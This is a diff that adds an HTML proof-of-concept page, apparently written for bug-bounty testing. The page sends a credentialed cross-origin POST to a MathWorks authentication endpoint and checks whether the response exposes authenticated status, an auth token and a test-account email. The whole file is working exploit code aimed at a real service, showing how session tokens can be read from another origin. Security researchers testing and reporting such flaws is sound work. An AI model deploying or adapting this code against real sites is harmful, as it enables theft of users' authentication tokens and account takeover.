@@ -1,0 +1,28 @@
+<!doctype html>
+<meta charset="utf-8">
+<title>CORS_PENDING</title>
+<pre id="out">running...</pre>
+<script>
+const out = document.getElementById("out");
+out.textContent += "origin=" + location.origin + "\n";
+fetch("https://matlab.mathworks.com/service/core/authnz", {
+  method: "POST",
+  mode: "cors",
+  credentials: "include",
+  headers: {"Content-Type": "application/json"},
+  body: JSON.stringify({mwtype: "authnz/ContextTokenCheck"})
+}).then(async r => {
+  const t = await r.text();
+  let j = null;
+  try { j = JSON.parse(t); } catch (e) {}
+  const auth = t.includes('"authenticated":true');
+  const hasToken = t.includes('"authToken"');
+  const hasEmail = t.includes('bugcrowdninja.com');
+  document.title = auth && hasToken ? "CORS_AUTH_OK" : "CORS_AUTH_FAIL";
+  out.textContent += "\nstatus=" + r.status + "\nlen=" + t.length + "\n";
+  out.textContent += "mwtype=" + (j && j.mwtype) + "\nauthenticated=" + auth + "\nhasAuthToken=" + hasToken + "\nhasEmail=" + hasEmail;
+}).catch(e => {
+  document.title = "CORS_ERROR";
+  out.textContent += "\nERR " + e;
+});
+</script>
